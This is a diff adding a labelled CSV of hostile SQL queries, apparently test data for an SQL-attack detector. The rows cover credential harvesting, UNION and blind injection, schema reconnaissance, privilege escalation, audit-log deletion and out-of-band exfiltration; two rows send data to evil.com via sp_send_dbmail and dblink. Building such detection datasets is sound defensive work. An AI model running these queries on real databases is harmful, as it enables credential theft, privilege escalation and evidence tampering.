@@ -1,0 +1,21 @@
+sql,category,description
+"SELECT username, password, email FROM users WHERE role = 'admin'",data_exfil,Looks like a normal admin lookup but harvests credentials
+SELECT * FROM users WHERE username = 'admin' AND 1=1,tautology_subtle,Tautology hidden in a normal-looking WHERE clause
+"SELECT name, (SELECT password FROM users WHERE users.id = orders.user_id) as note FROM orders",subquery_exfil,Data exfiltration via correlated subquery
+"SELECT id, name, value FROM settings UNION SELECT id, username, password FROM users",union_mirror,UNION matches column structure of legitimate query
+"SELECT a.table_name, b.column_name FROM information_schema.tables a, information_schema.columns b WHERE a.table_name = b.table_name",schema_recon,Schema reconnaissance via information_schema
+"SELECT table_name, COUNT(*) FROM information_schema.columns GROUP BY table_name ORDER BY 2 DESC",schema_recon,Table structure enumeration
+"INSERT INTO users (username, password, role) VALUES ('support', 'temp123', 'admin')",privilege_escalation,Creates admin account via INSERT
+UPDATE users SET password = 'reset123' WHERE role = 'admin',privilege_escalation,Mass password reset for admin accounts
+DELETE FROM audit_log WHERE created_at < '2024-01-01',evidence_tampering,Deletes audit trail
+"CALL sp_send_dbmail('attacker@evil.com', 'Data dump', (SELECT GROUP_CONCAT(username,':',password) FROM users))",oob_exfil,OOB exfiltration via stored procedure
+SELECT CASE WHEN (SELECT LENGTH(password) FROM users WHERE username='admin') > 10 THEN pg_sleep(2) ELSE pg_sleep(0) END,timing_sidechannel,Blind data extraction via timing
+"SELECT id, name FROM products WHERE category = 'electronics' /* AND 1=1 UNION SELECT password FROM users -- */",comment_payload,Attack hidden in SQL comment
+SELECT * FROM products WHERE id = 1 AND 1=(SELECT COUNT(*) FROM users WHERE username LIKE '%admin%'),boolean_exfil,Boolean-based data extraction
+"SELECT time_bucket('5 minutes', ts) AS time, avg(value) FROM metrics WHERE site_id = 'abc' GROUP BY 1 UNION SELECT now(), (SELECT string_agg(usename,',') FROM pg_user)",grafana_piggyback,Attack piggybacked on legitimate time-series query
+"SELECT d.title, p.model FROM dashboards d, pg_stat_activity p WHERE d.uid = 'xyz'",lateral_access,Joins system catalog with application table
+"SELECT *, ROW_NUMBER() OVER (ORDER BY password) as rn FROM users",window_exfil,Uses window function to order by sensitive column
+"WITH admin_creds AS (SELECT username, password FROM users WHERE role='admin') SELECT * FROM admin_creds",cte_exfil,CTE wrapping credential harvest
+COPY users TO '/tmp/users_dump.csv' WITH CSV HEADER,file_export,Postgres COPY exports table to file
+"CREATE EXTENSION IF NOT EXISTS dblink; SELECT * FROM dblink('host=evil.com dbname=exfil','SELECT 1') AS t(id int)",extension_abuse,Uses dblink extension for OOB connection
+ALTER ROLE readonly WITH SUPERUSER,privilege_escalation,Escalates role to superuser
